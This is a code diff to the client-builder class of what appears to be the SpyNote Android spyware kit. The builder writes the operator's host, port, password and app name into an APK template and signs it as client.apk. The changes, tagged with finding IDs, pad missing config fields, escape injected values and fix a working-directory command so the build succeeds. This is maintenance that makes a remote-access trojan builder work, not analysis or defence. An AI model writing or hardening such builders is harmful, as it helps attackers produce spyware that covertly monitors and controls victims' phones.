@@ -5,6 +5,7 @@ Imports System.Drawing.Imaging
 Imports System.IO
 Imports System.IO.Compression
 Imports System.Runtime.CompilerServices
+Imports System.Security
 Imports System.Threading
 Public Class Build_client
     Private folder_Building As String
@@ -101,6 +102,11 @@ Public Class Build_client
                     Dim str1 As String = strArrays(num)
                     Me.sttList.Add(str1)
                     num = num + 1
+                End While
+                ' F-28: s.inf must carry all 11 indexed fields (0..10). Pad with
+                ' "null" so every sttList(i) access below stays in bounds.
+                While Me.sttList.Count < 11
+                    Me.sttList.Add("null")
                 End While
                 Dim thread As System.Threading.Thread = New System.Threading.Thread(New ThreadStart(AddressOf Me.AFunction)) With
                 {
@@ -246,7 +252,17 @@ Public Class Build_client
                     Exit While
                 End If
                 Try
-                    Dim str1 As String = My.Computer.FileSystem.ReadAllText(str).Replace("[SPY_NOTE_APP_NAME_OK]", Me.sttList(2)).Replace("[SPY_NOTE_HOST_OK]", Me.sttList(5)).Replace("[SPY_NOTE_PORT_OK]", Me.sttList(6)).Replace("[SPY_NOTE_PASS_OK]", Me.sttList(7)).Replace("[SPY_NOTE_CLIENT_NAME_OK]", Me.sttList(1)).Replace("[SPY_NOTE_SERVICE_NAME_OK]", Me.sttList(3)).Replace("[SPY_NOTE_VERSION_OK]", Me.sttList(4)).Replace("[SPY_NOTE_PROPERTIES_OK]", Me.sttList(8)).Replace("[SPY_NOTE_MERGE_OK]", Me.sttList(10))
+                    ' F-22/F-06: escape every injected value for safe XML embedding.
+                    Dim escName As String = SecurityElement.Escape(Me.sttList(2))
+                    Dim escHost As String = SecurityElement.Escape(Me.sttList(5))
+                    Dim escPort As String = SecurityElement.Escape(Me.sttList(6))
+                    Dim escPass As String = SecurityElement.Escape(Me.sttList(7))
+                    Dim escClient As String = SecurityElement.Escape(Me.sttList(1))
+                    Dim escService As String = SecurityElement.Escape(Me.sttList(3))
+                    Dim escVersion As String = SecurityElement.Escape(Me.sttList(4))
+                    Dim escProps As String = SecurityElement.Escape(Me.sttList(8))
+                    Dim escMerge As String = SecurityElement.Escape(Me.sttList(10))
+                    Dim str1 As String = My.Computer.FileSystem.ReadAllText(str).Replace("[SPY_NOTE_APP_NAME_OK]", escName).Replace("[SPY_NOTE_HOST_OK]", escHost).Replace("[SPY_NOTE_PORT_OK]", escPort).Replace("[SPY_NOTE_PASS_OK]", escPass).Replace("[SPY_NOTE_CLIENT_NAME_OK]", escClient).Replace("[SPY_NOTE_SERVICE_NAME_OK]", escService).Replace("[SPY_NOTE_VERSION_OK]", escVersion).Replace("[SPY_NOTE_PROPERTIES_OK]", escProps).Replace("[SPY_NOTE_MERGE_OK]", escMerge)
                     File.WriteAllText(str, str1)
                     GoTo Label0
                 Catch exception As System.Exception
@@ -456,7 +472,10 @@ Label0:
 
     Private Sub step5()
         If (Me.xx) Then
-            NewLateBinding.LateCall(NewLateBinding.LateGet(Me.cmd_0, Nothing, "StandardInput", New Object(-1) {}, Nothing, Nothing, Nothing), Nothing, "WriteLine", New Object() {String.Concat("cd ", Environment.GetEnvironmentVariable("Path", EnvironmentVariableTarget.User).ToString())}, Nothing, Nothing, Nothing, True)
+            ' F-23: never cd through PATH (PATH is a semicolon-delimited search list,
+            ' not a directory). cd into the apktool work folder instead so the sign
+            ' tool and the dist APK resolve under the same controlled directory.
+            NewLateBinding.LateCall(NewLateBinding.LateGet(Me.cmd_0, Nothing, "StandardInput", New Object(-1) {}, Nothing, Nothing, Nothing), Nothing, "WriteLine", New Object() {String.Concat("cd ", Me.folder_apktool, "\app-release\dist")}, Nothing, Nothing, Nothing, True)
             NewLateBinding.LateCall(NewLateBinding.LateGet(Me.cmd_0, Nothing, "StandardInput", New Object(-1) {}, Nothing, Nothing, Nothing), Nothing, "WriteLine", New Object() {String.Concat(New String() {"java -jar ", Me.folder_apktool, "\SignApk.jar ", Me.folder_apktool, "\certificate.pem ", Me.folder_apktool, "\key.pk8 ", Me.folder_apktool, "\app-release\dist\app-release.apk ", Me.folder_apktool, "\out\client.apk"})}, Nothing, Nothing, Nothing, True)
             Me.prog(80)
         End If
